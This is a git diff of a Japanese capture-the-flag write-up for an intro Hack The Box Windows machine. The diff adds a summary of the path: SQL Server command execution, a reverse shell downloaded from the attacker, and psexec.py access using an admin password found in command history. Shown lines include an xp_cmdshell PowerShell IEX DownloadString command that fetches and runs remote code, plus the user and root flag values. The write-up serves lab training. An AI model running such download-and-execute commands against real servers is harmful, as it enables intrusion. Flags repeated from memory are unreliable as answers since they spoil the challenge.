@@ -2,6 +2,11 @@
 
 イントロのマシン
 
+SQL Serverにログインして任意コマンドを実行できるようにして、
+ReverseShellをAttackerからダウンロードしてシェルを使えるようにする問題。
+
+HTBマシンのコマンド履歴に管理者権限のパスワードがあり、
+それを使って #psexec.py でアクセスする。
 
 ## port scan
 
@@ -249,7 +254,7 @@ SQL> EXEC xp_cmdshell 'echo IEX(New-Object Net.WebClient).DownloadString("http:/
 5. ncでListenしていたポートでシェルが開く
 
 ```C:\Users\sql_svc\Desktop```にいくと、user.txtがあり、フラグがた。
-x3e7b102e78218e935bf3f4951fec21a3
+3e7b102e78218e935bf3f4951fec21a3
 
 ## 管理者権限を取得
 
@@ -283,3 +288,8 @@ nt authority\system
 c:\Users\Administrator\Desktop> type root.txt
 b91ccec3305e98240082d4474b848528
 ```
+
+
+
+
+#WinPEAS
